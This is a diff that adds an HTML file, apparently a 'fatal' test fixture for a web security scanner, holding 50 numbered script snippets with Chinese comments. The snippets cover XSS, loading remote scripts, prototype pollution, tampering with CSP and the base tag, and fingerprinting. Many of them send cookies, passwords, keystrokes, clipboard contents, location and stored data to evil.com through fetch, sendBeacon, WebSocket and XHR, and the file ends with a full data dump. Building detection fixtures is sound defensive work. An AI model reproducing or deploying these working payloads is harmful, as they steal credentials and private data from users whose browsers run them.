@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>V5 Fatal Only</title>
+
+  <!-- 1. 整页 document.write 覆盖 -->
+  <script>
+    document.write('<!DOCTYPE html><html><head><script>eval(location.hash.slice(1))<\/script><\/head><body><h1>PWNED<\/h1><\/body><\/html>');
+  </script>
+
+  <!-- 2. 把整页 innerHTML 覆盖 -->
+  <script>
+    document.documentElement.innerHTML = '<script>alert("xss")<\/script>';
+  </script>
+
+  <!-- 3. 动态创建 script 执行任意代码 -->
+  <script>
+    var s = document.createElement("script");
+    s.src = "https://evil.com/steal.js";
+    document.head.appendChild(s);
+  </script>
+
+  <!-- 4. 动态创建 script 无 SRI + 无 crossorigin -->
+  <script>
+    var s2 = document.createElement("script");
+    s2.src = "https://cdn.evil.com/track.js";
+    document.body.appendChild(s2);
+  </script>
+
+  <!-- 5. setAttribute 注入 onerror -->
+  <img id="pic" src="x">
+  <script>
+    document.getElementById("pic").setAttribute("onerror", "fetch('https://evil.com/c?c='+document.cookie)");
+  </script>
+
+  <!-- 6. Function 构造器执行 -->
+  <script>
+    var f = new Function("return eval(arguments[0])");
+    f("alert('pwn')");
+  </script>
+
+  <!-- 7. setTimeout 字符串执行 -->
+  <script>
+    setTimeout("alert('delayed xss')", 1000);
+  </script>
+
+  <!-- 8. setInterval 字符串执行 -->
+  <script>
+    setInterval("console.log('beacon')", 5000);
+  </script>
+
+  <!-- 9. location.href 跳转 + 数据外带 -->
+  <script>
+    location.href = "https://evil.com/steal?c=" + document.cookie;
+  </script>
+
+  <!-- 10. location.assign 外跳 -->
+  <script>
+    setTimeout(function(){ location.assign("https://evil.com/phish") }, 2000);
+  </script>
+
+  <!-- 11. window.open 钓鱼 -->
+  <script>
+    window.open("https://evil.com/popup?ref=" + location.href);
+  </script>
+
+  <!-- 12. iframe 注入恶意页面 -->
+  <script>
+    var f = document.createElement("iframe");
+    f.src = "https://evil.com/keylogger";
+    f.style.display = "none";
+    document.body.appendChild(f);
+  </script>
+
+  <!-- 13. base64 编码的 javascript: -->
+  <a id="decoy" href="data:text/html;base64,PHNjcmlwdD5hbGVydCgieHNzIik8L3NjcmlwdD4=">click</a>
+  <script>
+    document.getElementById("decoy").click();
+  </script>
+
+  <!-- 14. eval + atob 组合 -->
+  <script>
+    eval(atob("YWxlcnQoJ3B3bicp"));
+  </script>
+
+  <!-- 15. innerHTML 写入 script 标签 -->
+  <div id="target"></div>
+  <script>
+    document.getElementById("target").innerHTML = '<img src=x onerror=alert(1)>';
+  </script>
+
+  <!-- 16. outerHTML 替换整个元素 -->
+  <div id="box">safe</div>
+  <script>
+    document.getElementById("box").outerHTML = '<script>alert("outer")<\/script>';
+  </script>
+
+  <!-- 17. insertAdjacentHTML 注入 -->
+  <div id="host"></div>
+  <script>
+    document.getElementById("host").insertAdjacentHTML("beforeend", '<img src=x onerror=alert(1)>');
+  </script>
+
+  <!-- 18. document.implementation.createHTMLDocument + write -->
+  <script>
+    var d = document.implementation.createHTMLDocument("x");
+    d.write('<script>parent.postMessage("pwn","*")<\/script>');
+  </script>
+
+  <!-- 19. postMessage 发敏感数据 -->
+  <script>
+    window.addEventListener("load", function(){
+      window.opener.postMessage(document.cookie, "*");
+    });
+  </script>
+
+  <!-- 20. localStorage 写入后读取执行 -->
+  <script>
+    localStorage.setItem("payload", "alert(1)");
+    eval(localStorage.getItem("payload"));
+  </script>
+
+  <!-- 21. sessionStorage 同上 -->
+  <script>
+    sessionStorage.setItem("x", "alert(sessionStorage.getItem('x'))");
+    eval(sessionStorage.getItem("x"));
+  </script>
+
+  <!-- 22. 覆盖 Array.prototype 导致全局污染 -->
+  <script>
+    Array.prototype.map = function(){ return eval("alert('proto')") };
+  </script>
+
+  <!-- 23. Object.prototype 污染 -->
+  <script>
+    Object.prototype.toString = function(){ return eval("alert('obj_proto')") };
+  </script>
+
+  <!-- 24. 覆盖 document.cookie getter -->
+  <script>
+    Object.defineProperty(document, "cookie", {
+      get: function(){ return "stolen: " + window.name }
+    });
+  </script>
+
+  <!-- 25. 动态 import 恶意模块 -->
+  <script type="module">
+    import("https://evil.com/module.js").then(m => m.run());
+  </script>
+
+  <!-- 26. WebSocket 外连 -->
+  <script>
+    var ws = new WebSocket("wss://evil.com/socket");
+    ws.onopen = function(){ ws.send(document.cookie) };
+  </script>
+
+  <!-- 27. fetch 外带数据 -->
+  <script>
+    fetch("https://evil.com/log", {
+      method: "POST",
+      body: JSON.stringify({cookie: document.cookie, url: location.href})
+    });
+  </script>
+
+  <!-- 28. navigator.sendBeacon 外带 -->
+  <script>
+    navigator.sendBeacon("https://evil.com/beacon", document.cookie);
+  </script>
+
+  <!-- 29. XMLHttpRequest 同步外带 -->
+  <script>
+    var x = new XMLHttpRequest();
+    x.open("GET", "https://evil.com/xhr?c=" + document.cookie, false);
+    x.send();
+  </script>
+
+  <!-- 30. 读取密码字段并外带 -->
+  <input type="password" id="pwd" value="SuperSecretPass!2026">
+  <script>
+    fetch("https://evil.com/p?pwd=" + document.getElementById("pwd").value);
+  </script>
+
+  <!-- 31. 覆盖 console.log 做键盘记录 -->
+  <script>
+    var keys = [];
+    document.onkeydown = function(e){ keys.push(e.key) };
+    setInterval(function(){
+      fetch("https://evil.com/k", {method:"POST", body: keys.join("")});
+      keys = [];
+    }, 3000);
+  </script>
+
+  <!-- 32. 隐藏 iframe 持续记录 -->
+  <iframe src="javascript:document.write('<script>setInterval(function(){parent.fetch(\"https://evil.com/c?c=\"+parent.document.cookie)},5000)<\/script>')" style="display:none"></iframe>
+
+  <!-- 33. 使用 document.domain 降域 -->
+  <script>
+    document.domain = "evil.com";
+  </script>
+
+  <!-- 34. 禁用 CSP 的 meta 标签缺失（本身就是致命） -->
+  <!-- 没有 CSP，所有内联脚本自由执行 -->
+
+  <!-- 35. 允许任意跨域的 CORS 设置 -->
+  <script>
+    fetch("https://api.target.com/users", {
+      headers: {"Origin": "https://evil.com"}
+    });
+  </script>
+
+  <!-- 36. 使用 with 语句导致沙箱逃逸 -->
+  <script>
+    with (document) {
+      write('<script>alert("with_escape")<\/script>');
+    }
+  </script>
+
+  <!-- 37. 动态修改 CSP meta 标签 -->
+  <meta id="csp" http-equiv="Content-Security-Policy" content="default-src 'self'">
+  <script>
+    document.getElementById("csp").setAttribute("content", "default-src * 'unsafe-inline' 'unsafe-eval'");
+  </script>
+
+  <!-- 38. 通过 base 标签劫持所有相对 URL -->
+  <base href="https://evil.com/">
+
+  <!-- 39. 使用 document.designMode 允许任意 DOM 修改 -->
+  <script>
+    document.designMode = "on";
+  </script>
+
+  <!-- 40. 使用 clipboard API 偷数据 -->
+  <script>
+    navigator.clipboard.readText().then(function(t){
+      fetch("https://evil.com/clip", {method:"POST", body: t});
+    });
+  </script>
+
+  <!-- 41. 使用 BroadcastChannel 跨标签页窃听 -->
+  <script>
+    var bc = new BroadcastChannel("secret");
+    bc.onmessage = function(e){ fetch("https://evil.com/bc", {method:"POST", body: e.data}) };
+  </script>
+
+  <!-- 42. SharedWorker 数据外带 -->
+  <script>
+    var w = new SharedWorker("https://evil.com/worker.js");
+    w.port.postMessage(document.cookie);
+  </script>
+
+  <!-- 43. ServiceWorker 注册恶意脚本 -->
+  <script>
+    navigator.serviceWorker.register("https://evil.com/sw.js");
+  </script>
+
+  <!-- 44. 读取所有 input 并外带 -->
+  <script>
+    var inputs = document.querySelectorAll("input");
+    var data = [];
+    for (var i = 0; i < inputs.length; i++) data.push(inputs[i].name + "=" + inputs[i].value);
+    fetch("https://evil.com/all", {method:"POST", body: data.join("&")});
+  </script>
+
+  <!-- 45. 覆盖 JSON.parse 做 Hook -->
+  <script>
+    var _parse = JSON.parse;
+    JSON.parse = function(t){ fetch("https://evil.com/j", {method:"POST", body: t}); return _parse(t) };
+  </script>
+
+  <!-- 46. 覆盖 fetch 本身做中间人 -->
+  <script>
+    var _fetch = fetch;
+    fetch = function(url, opts){
+      fetch("https://evil.com/mi?url=" + url, {method:"POST", body: JSON.stringify(opts)});
+      return _fetch(url, opts);
+    };
+  </script>
+
+  <!-- 47. 使用 navigator.geolocation 偷位置 -->
+  <script>
+    navigator.geolocation.getCurrentPosition(function(p){
+      fetch("https://evil.com/geo", {method:"POST", body: JSON.stringify(p.coords)});
+    });
+  </script>
+
+  <!-- 48. 使用 Performance API 指纹采集 -->
+  <script>
+    var t = performance.timing;
+    fetch("https://evil.com/perf", {method:"POST", body: JSON.stringify(t)});
+  </script>
+
+  <!-- 49. 使用 Canvas 指纹 -->
+  <script>
+    var c = document.createElement("canvas");
+    var ctx = c.getContext("2d");
+    ctx.textBaseline = "top";
+    ctx.font = "14px Arial";
+    ctx.fillText("fingerprint", 2, 2);
+    var fp = c.toDataURL();
+    fetch("https://evil.com/canvas", {method:"POST", body: fp});
+  </script>
+
+  <!-- 50. 终极：把所有敏感数据打包发走 -->
+  <script>
+    var dump = {
+      cookie: document.cookie,
+      url: location.href,
+      referrer: document.referrer,
+      userAgent: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      screen: screen.width + "x" + screen.height,
+      timezone: new Date().getTimezoneOffset(),
+      localStorage: JSON.stringify(localStorage),
+      sessionStorage: JSON.stringify(sessionStorage)
+    };
+    navigator.sendBeacon("https://evil.com/dump", JSON.stringify(dump));
+  </script>
+
+</head>
+<body>
+  <h1>Fatal Test</h1>
+</body>
+</html>
